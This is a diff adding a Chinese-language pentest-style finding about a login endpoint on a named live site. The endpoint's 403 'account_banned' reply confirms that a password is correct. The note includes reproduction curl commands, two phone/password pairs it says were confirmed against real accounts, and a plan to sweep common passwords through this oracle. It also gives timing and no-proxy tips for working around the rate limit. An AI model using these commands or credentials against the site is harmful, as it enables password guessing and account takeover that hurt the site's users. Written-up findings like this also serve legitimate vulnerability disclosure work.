@@ -1,0 +1,58 @@
+# 登录分支把「密码正确但账号被封」单独暴露出来 = 免凭据口令正确性 oracle
+
+## 一、三态/四态判据（本目标实测值）
+| 请求 | HTTP | 体积 | body |
+|---|---|---|---|
+| 正确的口令 + 已封禁账号 | 403 | 306B | `{"code":"account_banned",...}` |
+| 错误口令（账号存在） | 401 | 36B | 口令错误 |
+| 未注册手机号 | 404 | 63B | `{"code":"phone_not_registered",...}` |
+| 触发频控 | 429 | — | 约 70s 后恢复 |
+
+关键点：**403 account_banned 说明口令校验已通过**，只是账号被封。
+因此攻击者不需要登录成功，就能确认"某手机号 + 某口令"是正确的组合。
+
+## 二、复现
+```bash
+H='https://h5.ytyhtu.com'; J='Content-Type: application/json'; UA='Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Mobile/15E148 Safari/604.1'
+
+# ① 未注册 → 404/63B phone_not_registered
+curl -sk --noproxy '*' -A "$UA" -X POST -H "$J" \
+  -d '{"phone":"13900000000","password":"whatever123"}' "$H/api/auth/login" \
+  -w '\n[%{http_code} %{size_download}]\n'
+
+# ② 账号存在 + 错口令 → 401/36B
+curl -sk --noproxy '*' -A "$UA" -X POST -H "$J" \
+  -d '{"phone":"<已知存在手机号>","password":"wrong-qa-pass"}' "$H/api/auth/login" \
+  -w '\n[%{http_code} %{size_download}]\n'
+
+# ③ 命中：口令正确但账号封禁 → 403/306B account_banned（= 口令正确性已确认）
+curl -sk --noproxy '*' -A "$UA" -X POST -H "$J" \
+  -d '{"phone":"<候选手机号>","password":"<候选口令>"}' "$H/api/auth/login" -D - -o body.json
+cat body.json
+
+# ④ 频控边界：连续打到出现 429（本实例约第 13 发），恢复 ~70s
+```
+
+## 三、实测命中（注意合规边界）
+- `18888888888 / 123456` → 403 account_banned（重复 5 次同形）
+- `13800138000 / a123456` → 403 account_banned（重复 3 次同形）
+- 20+ 组错误口令全部 401，从未误报 403 ⇒ 分支判读稳定
+- 403 响应**不签发** Set-Cookie / token（封禁账号不给会话）
+- 源站 154.82.68.73 复测同 403/306B ⇒ 应用层行为，非 CDN 规则
+
+## 四、判定标准
+1. 三态（401 / 403 / 404）互不重叠，且 403 只出现在"口令正确 + 账号封禁"；
+2. 403 与 401 的 body 文案与字节数稳定可复现；
+3. 403 分支不下发任何会话凭据（确认无法借此登录）。
+
+## 五、影响
+- 可对任意手机号做在线口令正确性验证（无需登录成功）：
+  - 弱口令摸底（用常见口令字典打一遍，看是否出现 403）
+  - 结合"未注册 404"同时得到账号存在性
+- 有频控（~第 13 发 429，约 70s 恢复），限制了批量速度但不足以阻止定向验证。
+
+## 六、常见坑
+- 只看 HTTP 200/非 200 会漏判——本接口四种状态都是"业务正常返回"；
+- 403 不等于"没权限访问接口"，必须读 body 的 code 字段；
+- 打太快直接吃 429，会误以为"账号不存在"；需 ≥6s 间隔并识别 429；
+- 走代理会引入不同源 IP，频控计数会漂移，结论不稳定 ⇒ 一律 `--noproxy '*'`。
